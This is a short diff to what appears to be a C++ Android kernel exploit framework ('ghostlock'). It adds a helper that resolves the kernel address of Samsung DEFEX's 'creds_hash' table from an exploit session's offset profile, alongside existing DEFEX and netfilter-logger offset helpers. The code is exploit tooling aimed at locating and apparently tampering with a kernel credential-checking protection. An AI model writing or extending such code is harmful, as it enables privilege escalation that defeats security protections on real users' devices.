@@ -23,7 +23,8 @@ namespace ghostlock::profile {
     }
 
     /* Optional Samsung DEFEX targets (`kernel.symbols.defex_features`,
-     * `kernel.symbols.defex_creds_ready`). 0 when absent. */
+     * `kernel.symbols.defex_creds_ready`, `kernel.symbols.defex_creds_hash`).
+     * 0 when absent. */
     inline uintptr_t defex_features_image() {
         const kernel_offsets *values = ghostlock::session::g_exploit_session.profile.values();
         if (!values || values->offsets.defex_features == 0) return 0;
@@ -34,6 +35,14 @@ namespace ghostlock::profile {
         const kernel_offsets *values = ghostlock::session::g_exploit_session.profile.values();
         if (!values || values->offsets.defex_creds_ready == 0) return 0;
         return ghostlock::kernel::KIMAGE_TEXT_BASE + values->offsets.defex_creds_ready;
+    }
+
+    /* Image address of DEFEX `creds_hash` (tier2 base). Tier1 slots follow at
+     * +0x40000 and are indexed by tgid. 0 when the profile omits it. */
+    inline uintptr_t defex_creds_hash_image() {
+        const kernel_offsets *values = ghostlock::session::g_exploit_session.profile.values();
+        if (!values || values->offsets.defex_creds_hash == 0) return 0;
+        return ghostlock::kernel::KIMAGE_TEXT_BASE + values->offsets.defex_creds_hash;
     }
 
     inline uintptr_t slide_nfulnl_logger() {
